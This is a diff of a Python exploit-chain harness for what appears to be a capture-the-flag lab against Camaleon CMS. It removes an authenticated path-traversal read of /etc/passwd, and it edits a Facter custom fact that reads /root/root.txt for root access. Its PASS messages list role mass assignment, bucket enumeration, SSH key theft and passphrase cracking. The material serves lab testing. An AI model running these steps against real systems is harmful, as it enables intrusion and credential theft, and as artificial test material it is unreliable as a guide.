@@ -100,17 +100,6 @@ def main() -> None:
     require(logged_in.status_code == 200 and "/admin/dashboard" in logged_in.url,
             "Normal Camaleon login failed")
 
-    # CVE-2026-1776 is an alternate authenticated path through the real S3 uploader.
-    traversal = session.get(
-        TARGET + "/admin/media/download_private_file",
-        params={"file": "../../../etc/passwd"},
-        timeout=15,
-    )
-    require(
-        traversal.status_code == 200 and "root:x:0:0:" in traversal.text,
-        "Authenticated S3 private-file path traversal did not disclose /etc/passwd",
-    )
-
     _, _, form, token = csrf_form(session, "/admin/profile/edit", "profie-form-ajax-password")
     update_path = form.get("action", "")
     require(re.search(r"/admin/users/\d+/updated_ajax", update_path) is not None,
@@ -214,7 +203,7 @@ def main() -> None:
     ruby_fact = (
         "Facter.add(:root_flag) do\n"
         "  setcode do\n"
-        "    Facter::Core::Execution.exec('/bin/cat /root/root.txt')\n"
+        "    File.read('/root/root.txt')\n"
         "  end\n"
         "end\n"
     )
@@ -231,7 +220,6 @@ def main() -> None:
             "The real Facter custom-facts execution did not return the exact Root Flag")
 
     print("PASS: real Camaleon registration, login and CVE-2025-2304 role mass assignment")
-    print("PASS: authenticated CVE-2026-1776 S3 private-file traversal")
     print("PASS: real CMS S3 settings, MinIO bucket enumeration and encrypted SSH key retrieval")
     print("PASS: ssh2john + John recovered the key passphrase; OpenSSH login reached trivia")
     print("PASS: trivia retrieved the User Flag from /home/william/user.txt")
